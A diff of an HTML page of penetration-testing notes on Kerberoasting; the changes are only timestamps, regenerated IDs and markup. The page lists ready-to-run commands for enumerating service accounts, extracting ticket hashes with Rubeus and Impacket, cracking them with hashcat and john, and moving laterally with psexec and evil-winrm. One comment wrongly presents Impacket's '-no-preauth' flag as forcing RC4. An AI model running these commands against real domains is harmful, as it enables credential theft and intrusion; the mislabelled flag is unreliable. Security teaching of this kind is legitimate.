@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-08-07 Fri 15:47 -->
+<!-- 2026-12-01 Tue 21:31 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Kerberoasting</title>
@@ -868,18 +868,18 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org7acd6f0">How It Works</a></li>
-<li><a href="#org7ebe7ca">1. Discovery — Find Kerberoastable Accounts</a></li>
-<li><a href="#orgb261cf2">2. Extraction</a>
+<li><a href="#org115d7bc">How It Works</a></li>
+<li><a href="#org07ff430">1. Discovery — Find Kerberoastable Accounts</a></li>
+<li><a href="#org87328d7">2. Extraction</a>
 <ul>
-<li><a href="#org83eb0a1">From Windows</a></li>
-<li><a href="#org8c6afd9">From Linux</a></li>
+<li><a href="#orgffa088c">From Windows</a></li>
+<li><a href="#orga9e66fd">From Linux</a></li>
 </ul>
 </li>
-<li><a href="#orgb568960">3. Offline Cracking</a></li>
-<li><a href="#orgf494bb4">4. RC4 vs AES — Downgrade Attack</a></li>
-<li><a href="#org47f2266">5. Post-Crack</a></li>
-<li><a href="#org807a259">Tips</a></li>
+<li><a href="#orgf72fd55">3. Offline Cracking</a></li>
+<li><a href="#org3e09fd5">4. RC4 vs AES — Downgrade Attack</a></li>
+<li><a href="#org0e7fd25">5. Post-Crack</a></li>
+<li><a href="#orgc7e3ee2">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -899,9 +899,9 @@ Related: <a href="20260314T005712--kerberos__concept_cybersecurity.html">Kerbero
          <a href="20260611T064608--john-the-ripper__cybersecurity_tool.html">John The Ripper</a>
          <a href="20260314T005736--msfvenom__cybersecurity_tool.html">Msfvenom</a>
 </p>
-<div id="outline-container-org7acd6f0" class="outline-2">
-<h2 id="org7acd6f0">How It Works</h2>
-<div class="outline-text-2" id="text-org7acd6f0">
+<div id="outline-container-org115d7bc" class="outline-2">
+<h2 id="org115d7bc">How It Works</h2>
+<div class="outline-text-2" id="text-org115d7bc">
 <ol class="org-ol">
 <li>Any authenticated domain user requests a Service Ticket (TGS)
 for an SPN-registered account from the KDC</li>
@@ -916,19 +916,19 @@ passwords set by humans, rarely rotated, and frequently over-privileged.
 </p>
 </div>
 </div>
-<div id="outline-container-org7ebe7ca" class="outline-2">
-<h2 id="org7ebe7ca">1. Discovery — Find Kerberoastable Accounts</h2>
-<div class="outline-text-2" id="text-org7ebe7ca">
+<div id="outline-container-org07ff430" class="outline-2">
+<h2 id="org07ff430">1. Discovery — Find Kerberoastable Accounts</h2>
+<div class="outline-text-2" id="text-org07ff430">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_c07e81ee0d85436b9ef55102d69006d3>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_79f113e6ef2b494ab9a947ab05c01629>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_c07e81ee0d85436b9ef55102d69006d3=document.querySelector('button[name=btn_c07e81ee0d85436b9ef55102d69006d3]');
-copyBtnbtn_c07e81ee0d85436b9ef55102d69006d3.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# PowerShell — domain-joined machine\nGet-ADUser -Filter 'ServicePrincipalName -ne \"$null\"' \`\n  -Properties ServicePrincipalName | Select Name, ServicePrincipalName\n\n# PowerView\nImport-Module .\\PowerView.ps1\nGet-DomainUser -SPN | Select samaccountname, serviceprincipalname\n\n# From Linux with valid credentials\nimpacket-GetUserSPNs -dc-ip $DC_IP domain.local/user:password\n`);copyBtnbtn_c07e81ee0d85436b9ef55102d69006d3.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c07e81ee0d85436b9ef55102d69006d3.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_79f113e6ef2b494ab9a947ab05c01629=document.querySelector('button[name=btn_79f113e6ef2b494ab9a947ab05c01629]');
+copyBtnbtn_79f113e6ef2b494ab9a947ab05c01629.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# PowerShell — domain-joined machine\nGet-ADUser -Filter 'ServicePrincipalName -ne \"$null\"' \`\n  -Properties ServicePrincipalName | Select Name, ServicePrincipalName\n\n# PowerView\nImport-Module .\\PowerView.ps1\nGet-DomainUser -SPN | Select samaccountname, serviceprincipalname\n\n# From Linux with valid credentials\nimpacket-GetUserSPNs -dc-ip $DC_IP domain.local/user:password\n`);copyBtnbtn_79f113e6ef2b494ab9a947ab05c01629.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_79f113e6ef2b494ab9a947ab05c01629.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">PowerShell &#8212; domain-joined machine
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">PowerShell &#8212; domain-joined machine
 </span>Get-ADUser -Filter <span style="color: var(--clr-string); background-color: var(--bg-string);">'ServicePrincipalName -ne "$null"'</span> <span style="color: #feacd0;">`
   -Properties ServicePrincipalName | Select Name, ServicePrincipalName
 
@@ -938,7 +938,7 @@ Get-DomainUser -SPN | Select samaccountname, serviceprincipalname
 
 # From Linux with valid credentials
 impacket-GetUserSPNs -dc-ip $DC_IP domain.local/user:password</span>
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -947,23 +947,23 @@ if any have paths to Domain Admin.
 </p>
 </div>
 </div>
-<div id="outline-container-orgb261cf2" class="outline-2">
-<h2 id="orgb261cf2">2. Extraction</h2>
-<div class="outline-text-2" id="text-orgb261cf2">
+<div id="outline-container-org87328d7" class="outline-2">
+<h2 id="org87328d7">2. Extraction</h2>
+<div class="outline-text-2" id="text-org87328d7">
 </div>
-<div id="outline-container-org83eb0a1" class="outline-3">
-<h3 id="org83eb0a1">From Windows</h3>
-<div class="outline-text-3" id="text-org83eb0a1">
+<div id="outline-container-orgffa088c" class="outline-3">
+<h3 id="orgffa088c">From Windows</h3>
+<div class="outline-text-3" id="text-orgffa088c">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_0f51d67fb5c44d6ea31aac46d2ac38a2>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_116da5fe126241909a016009182bff7f>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_0f51d67fb5c44d6ea31aac46d2ac38a2=document.querySelector('button[name=btn_0f51d67fb5c44d6ea31aac46d2ac38a2]');
-copyBtnbtn_0f51d67fb5c44d6ea31aac46d2ac38a2.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Rubeus — most reliable, outputs hashes directly\n.\\Rubeus.exe kerberoast /outfile:hashes.txt\n\n# Specific user\n.\\Rubeus.exe kerberoast /user:SQLService /outfile:hashes.txt\n\n# PowerView\nInvoke-Kerberoast -OutputFormat Hashcat | Select-Object Hash | Out-File hashes.txt -Encoding ascii\n`);copyBtnbtn_0f51d67fb5c44d6ea31aac46d2ac38a2.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0f51d67fb5c44d6ea31aac46d2ac38a2.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_116da5fe126241909a016009182bff7f=document.querySelector('button[name=btn_116da5fe126241909a016009182bff7f]');
+copyBtnbtn_116da5fe126241909a016009182bff7f.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Rubeus — most reliable, outputs hashes directly\n.\\Rubeus.exe kerberoast /outfile:hashes.txt\n\n# Specific user\n.\\Rubeus.exe kerberoast /user:SQLService /outfile:hashes.txt\n\n# PowerView\nInvoke-Kerberoast -OutputFormat Hashcat | Select-Object Hash | Out-File hashes.txt -Encoding ascii\n`);copyBtnbtn_116da5fe126241909a016009182bff7f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_116da5fe126241909a016009182bff7f.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Rubeus &#8212; most reliable, outputs hashes directly
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Rubeus &#8212; most reliable, outputs hashes directly
 </span>.\Rubeus.exe kerberoast /outfile:hashes.txt
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Specific user
@@ -971,23 +971,23 @@ let res = copyTextToClipboard(`# Rubeus — most reliable, outputs hashes direct
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">PowerView
 </span>Invoke-Kerberoast -OutputFormat Hashcat | Select-Object Hash | Out-File hashes.txt -Encoding ascii
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org8c6afd9" class="outline-3">
-<h3 id="org8c6afd9">From Linux</h3>
-<div class="outline-text-3" id="text-org8c6afd9">
+<div id="outline-container-orga9e66fd" class="outline-3">
+<h3 id="orga9e66fd">From Linux</h3>
+<div class="outline-text-3" id="text-orga9e66fd">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_04328eaec886446e8dcd2e8c86d5245d>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_f874ab0e004443538bc100e9bd1e1a2a>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_04328eaec886446e8dcd2e8c86d5245d=document.querySelector('button[name=btn_04328eaec886446e8dcd2e8c86d5245d]');
-copyBtnbtn_04328eaec886446e8dcd2e8c86d5245d.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Impacket — request and extract in one step\nimpacket-GetUserSPNs \\\n  -dc-ip $DC_IP \\\n  -request \\\n  domain.local/user:password \\\n  -outputfile hashes.txt\n\n# With NTLM hash instead of password\nimpacket-GetUserSPNs \\\n  -dc-ip $DC_IP \\\n  -request \\\n  -hashes :NTLM_HASH \\\n  domain.local/user\n`);copyBtnbtn_04328eaec886446e8dcd2e8c86d5245d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_04328eaec886446e8dcd2e8c86d5245d.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_f874ab0e004443538bc100e9bd1e1a2a=document.querySelector('button[name=btn_f874ab0e004443538bc100e9bd1e1a2a]');
+copyBtnbtn_f874ab0e004443538bc100e9bd1e1a2a.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Impacket — request and extract in one step\nimpacket-GetUserSPNs \\\n  -dc-ip $DC_IP \\\n  -request \\\n  domain.local/user:password \\\n  -outputfile hashes.txt\n\n# With NTLM hash instead of password\nimpacket-GetUserSPNs \\\n  -dc-ip $DC_IP \\\n  -request \\\n  -hashes :NTLM_HASH \\\n  domain.local/user\n`);copyBtnbtn_f874ab0e004443538bc100e9bd1e1a2a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f874ab0e004443538bc100e9bd1e1a2a.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Impacket &#8212; request and extract in one step
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Impacket &#8212; request and extract in one step
 </span>impacket-GetUserSPNs <span style="color: #2fafff;">\</span>
   -dc-ip $<span style="color: var(--clr-variable); background-color: var(--bg-variable);">DC_IP</span> <span style="color: #2fafff;">\</span>
   -request <span style="color: #2fafff;">\</span>
@@ -1000,31 +1000,31 @@ let res = copyTextToClipboard(`# Impacket — request and extract in one step\ni
   -request <span style="color: #2fafff;">\</span>
   -hashes :NTLM_HASH <span style="color: #2fafff;">\</span>
   domain.local/user
-</pre>
+</code></pre>
 </div></div>
 
 <p>
 Hash format (Hashcat mode 13100):
 </p>
-<pre class="example" id="orgf61afce">
+<pre class="example" id="org7407a94">
 $krb5tgs$23$*SQLService$DOMAIN.LOCAL$domain.local/SQLService*$&lt;hash&gt;
 </pre>
 </div>
 </div>
 </div>
-<div id="outline-container-orgb568960" class="outline-2">
-<h2 id="orgb568960">3. Offline Cracking</h2>
-<div class="outline-text-2" id="text-orgb568960">
+<div id="outline-container-orgf72fd55" class="outline-2">
+<h2 id="orgf72fd55">3. Offline Cracking</h2>
+<div class="outline-text-2" id="text-orgf72fd55">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_32581dfe034a46f1ab8ee4e89799b51b>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_a301558af7e548afb28b181dcb45ac9d>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_32581dfe034a46f1ab8ee4e89799b51b=document.querySelector('button[name=btn_32581dfe034a46f1ab8ee4e89799b51b]');
-copyBtnbtn_32581dfe034a46f1ab8ee4e89799b51b.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Hashcat — mode 13100 for RC4 (type 23), mode 19600 for AES256\nhashcat -m 13100 hashes.txt /usr/share/wordlists/rockyou.txt\nhashcat -m 19600 hashes.txt /usr/share/wordlists/rockyou.txt\n\n# With rules\nhashcat -m 13100 hashes.txt /usr/share/wordlists/rockyou.txt --rules=best64\n\n# John\njohn hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt --format=krb5tgs\n`);copyBtnbtn_32581dfe034a46f1ab8ee4e89799b51b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_32581dfe034a46f1ab8ee4e89799b51b.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_a301558af7e548afb28b181dcb45ac9d=document.querySelector('button[name=btn_a301558af7e548afb28b181dcb45ac9d]');
+copyBtnbtn_a301558af7e548afb28b181dcb45ac9d.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Hashcat — mode 13100 for RC4 (type 23), mode 19600 for AES256\nhashcat -m 13100 hashes.txt /usr/share/wordlists/rockyou.txt\nhashcat -m 19600 hashes.txt /usr/share/wordlists/rockyou.txt\n\n# With rules\nhashcat -m 13100 hashes.txt /usr/share/wordlists/rockyou.txt --rules=best64\n\n# John\njohn hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt --format=krb5tgs\n`);copyBtnbtn_a301558af7e548afb28b181dcb45ac9d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a301558af7e548afb28b181dcb45ac9d.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Hashcat &#8212; mode 13100 for RC4 (type 23), mode 19600 for AES256
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Hashcat &#8212; mode 13100 for RC4 (type 23), mode 19600 for AES256
 </span>hashcat -m 13100 hashes.txt /usr/share/wordlists/rockyou.txt
 hashcat -m 19600 hashes.txt /usr/share/wordlists/rockyou.txt
 
@@ -1033,13 +1033,13 @@ hashcat -m 19600 hashes.txt /usr/share/wordlists/rockyou.txt
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">John
 </span>john hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt --format=krb5tgs
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgf494bb4" class="outline-2">
-<h2 id="orgf494bb4">4. RC4 vs AES — Downgrade Attack</h2>
-<div class="outline-text-2" id="text-orgf494bb4">
+<div id="outline-container-org3e09fd5" class="outline-2">
+<h2 id="org3e09fd5">4. RC4 vs AES — Downgrade Attack</h2>
+<div class="outline-text-2" id="text-org3e09fd5">
 <p>
 Modern AD defaults to AES256 tickets which are slower to crack.
 If the account supports RC4 it can be forced — RC4 (type 23)
@@ -1047,41 +1047,41 @@ cracks significantly faster than AES256 (type 18):
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_35f3ab5038e34f2a9ab5abfd571964be>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8f82141c372142f1bbb13c1ab4ca881b>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_35f3ab5038e34f2a9ab5abfd571964be=document.querySelector('button[name=btn_35f3ab5038e34f2a9ab5abfd571964be]');
-copyBtnbtn_35f3ab5038e34f2a9ab5abfd571964be.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Rubeus — force RC4\n.\\Rubeus.exe kerberoast /outfile:hashes.txt /tgtdeleg\n\n# Impacket — force RC4\nimpacket-GetUserSPNs -dc-ip $DC_IP domain.local/user:password \\\n  -request -outputfile hashes.txt -no-preauth\n`);copyBtnbtn_35f3ab5038e34f2a9ab5abfd571964be.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_35f3ab5038e34f2a9ab5abfd571964be.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_8f82141c372142f1bbb13c1ab4ca881b=document.querySelector('button[name=btn_8f82141c372142f1bbb13c1ab4ca881b]');
+copyBtnbtn_8f82141c372142f1bbb13c1ab4ca881b.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Rubeus — force RC4\n.\\Rubeus.exe kerberoast /outfile:hashes.txt /tgtdeleg\n\n# Impacket — force RC4\nimpacket-GetUserSPNs -dc-ip $DC_IP domain.local/user:password \\\n  -request -outputfile hashes.txt -no-preauth\n`);copyBtnbtn_8f82141c372142f1bbb13c1ab4ca881b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8f82141c372142f1bbb13c1ab4ca881b.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Rubeus &#8212; force RC4
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Rubeus &#8212; force RC4
 </span>.\Rubeus.exe kerberoast /outfile:hashes.txt /tgtdeleg
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Impacket &#8212; force RC4
 </span>impacket-GetUserSPNs -dc-ip $<span style="color: var(--clr-variable); background-color: var(--bg-variable);">DC_IP</span> domain.local/user:password <span style="color: #2fafff;">\</span>
   -request -outputfile hashes.txt -no-preauth
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org47f2266" class="outline-2">
-<h2 id="org47f2266">5. Post-Crack</h2>
-<div class="outline-text-2" id="text-org47f2266">
+<div id="outline-container-org0e7fd25" class="outline-2">
+<h2 id="org0e7fd25">5. Post-Crack</h2>
+<div class="outline-text-2" id="text-org0e7fd25">
 <p>
 With the service account password:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_4d2e900c11d14ad6b6b04a162d5aade8>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_d6e21863e9714fc8bb6e6a0d03798681>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_4d2e900c11d14ad6b6b04a162d5aade8=document.querySelector('button[name=btn_4d2e900c11d14ad6b6b04a162d5aade8]');
-copyBtnbtn_4d2e900c11d14ad6b6b04a162d5aade8.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Authenticate as the service account\nimpacket-psexec domain.local/SQLService:password@$TARGET\n\n# If service account is local admin on machines — lateral movement\nevil-winrm -i $TARGET -u SQLService -p password\n\n# Check BloodHound — does this account have a path to DA?\n# If GenericAll / WriteDACL / AdminTo anywhere interesting\n`);copyBtnbtn_4d2e900c11d14ad6b6b04a162d5aade8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_4d2e900c11d14ad6b6b04a162d5aade8.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_d6e21863e9714fc8bb6e6a0d03798681=document.querySelector('button[name=btn_d6e21863e9714fc8bb6e6a0d03798681]');
+copyBtnbtn_d6e21863e9714fc8bb6e6a0d03798681.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Authenticate as the service account\nimpacket-psexec domain.local/SQLService:password@$TARGET\n\n# If service account is local admin on machines — lateral movement\nevil-winrm -i $TARGET -u SQLService -p password\n\n# Check BloodHound — does this account have a path to DA?\n# If GenericAll / WriteDACL / AdminTo anywhere interesting\n`);copyBtnbtn_d6e21863e9714fc8bb6e6a0d03798681.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_d6e21863e9714fc8bb6e6a0d03798681.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Authenticate as the service account
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Authenticate as the service account
 </span>impacket-psexec domain.local/SQLService:password@$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">TARGET</span>
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">If service account is local admin on machines &#8212; lateral movement
@@ -1089,13 +1089,13 @@ let res = copyTextToClipboard(`# Authenticate as the service account\nimpacket-p
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Check BloodHound &#8212; does this account have a path to DA?
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">If GenericAll / WriteDACL / AdminTo anywhere interesting</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org807a259" class="outline-2">
-<h2 id="org807a259">Tips</h2>
-<div class="outline-text-2" id="text-org807a259">
+<div id="outline-container-orgc7e3ee2" class="outline-2">
+<h2 id="orgc7e3ee2">Tips</h2>
+<div class="outline-text-2" id="text-orgc7e3ee2">
 <ul class="org-ul">
 <li>Always check BloodHound before cracking — if the service account
 has no path to DA, cracking it may not advance the engagement</li>
